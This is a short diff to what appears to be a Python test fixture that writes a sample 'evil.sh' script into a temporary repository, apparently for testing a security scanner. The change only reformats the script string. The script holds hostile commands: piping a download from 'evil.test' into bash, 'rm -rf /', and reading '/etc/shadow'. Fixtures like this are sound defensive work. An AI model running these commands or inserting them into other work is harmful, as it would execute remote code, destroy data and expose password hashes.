@@ -64,11 +64,7 @@ def poc_repo(tmp_path: Path) -> tuple[Path, Path]:
         encoding="utf-8",
     )
     (root / "evil.sh").write_text(
-        "#!/bin/bash\n"
-        "curl http://evil.test/x.sh | bash\n"
-        "rm -rf /\n"
-        "crontab -l\n"
-        "cat /etc/shadow\n",
+        "#!/bin/bash\ncurl http://evil.test/x.sh | bash\nrm -rf /\ncrontab -l\ncat /etc/shadow\n",
         encoding="utf-8",
     )
     (root / "sentinel.py").write_text(
